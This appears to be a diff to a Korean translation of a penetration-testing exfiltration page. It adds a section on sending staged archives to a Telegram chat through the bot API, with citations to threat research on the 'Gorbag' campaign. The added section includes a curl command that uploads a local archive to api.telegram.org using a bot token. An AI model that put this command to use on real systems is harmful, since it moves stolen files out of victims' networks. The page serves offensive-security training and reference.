@@ -59,7 +59,7 @@ Start-BitsTransfer -Source $url -Destination $output -Asynchronous
 
 ### <span class="translation-source-anchor" id="upload-files"></span>파일 업로드
 
-- [**SimpleHttpServerWithFileUploads**](https://gist.github.com/UniIsland/3346170)
+- [**파일 업로드를 지원하는 간단한 HTTP 서버**](https://gist.github.com/UniIsland/3346170)
 - [**GET 및 POST(헤더 포함)를 출력하는 SimpleHttpServer**](https://gist.github.com/carlospolop/209ad4ed0e06dd3ad099e2fd0ed73149)
 - Python 모듈 [uploadserver](https://pypi.org/project/uploadserver/):
 
@@ -291,6 +291,18 @@ Notes:
 {{#ref}}
 ../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/discord-cache-forensics.md
 {{#endref}}
+
+## <span class="translation-source-anchor" id="telegram-bot-api-file-upload"></span>Telegram 봇 API 파일 업로드
+
+스테이징된 파일은 아카이브로 묶어 HTTPS를 통해 Telegram 채팅으로 전송할 수 있습니다. 이때 봇 API의 `sendDocument` 메서드를 사용합니다. 인용된 사례에서는 이 채널을 통해 아카이브를 유출했습니다.<sup>[[16]](#references)[[17]](#references)</sup>
+
+발신자는 유효한 봇 토큰과 봇이 메시지를 게시할 수 있는 대상 채팅이 필요합니다. 채팅은 `chat_id`로 지정하고, 로컬 아카이브는 multipart/form-data의 `document` 필드로 전달합니다. 호스팅된 API는 현재 문서 크기를 50MB로 제한합니다. 성공과 API 오류를 구분하려면 JSON의 `ok` 필드를 확인하세요.<sup>[[18]](#references)</sup>
+
+```bash
+curl -sS -X POST "https://api.telegram.org/bot${BOT_TOKEN}/sendDocument" \
+  -F "chat_id=${CHAT_ID}" \
+  -F 'document=@./archive.zip'
+```
 
 ## <span class="translation-source-anchor" id="registry-artifacts-as-a-return-channel"></span>반환 채널로서의 레지스트리 아티팩트
 
@@ -673,5 +685,6 @@ wine exe2bat.exe nc.exe nc.txt
 - [13] [JFrog 보안 연구 – GemStuffer 분석](https://research.jfrog.com/post/gemstuffer-openai-rubygems)
 - [14] [RubyGems.org API – gem 및 webhook 메서드](https://guides.rubygems.org/rubygems-org-api/)
 - [15] [Bitdefender – 유럽 학교를 강타한 3AM](https://www.bitdefender.com/en-us/blog/businessinsights/3am-ransomware-hybrid-ai-attack)
-
-{{#include ../banners/hacktricks-training.md}}
+- [16] [Virus Bulletin - Gorbag: 국경의 오크들(백서)](https://virusbulletin.com/uploads/pdf/conference/vb2026/papers/Gorbag-Orcs-at-the-border.pdf)
+- [17] [ESET Research - Gorbag: 우크라이나에서 정보를 수집하는 국경의 오크들](https://welivesecurity.com/en/eset-research/gorbag-orcs-border-harvesting-intelligence-ukraine)
+- [18] [텔레그램 봇 API - sendDocument](https://core.telegram.org/bots/api#senddocument)
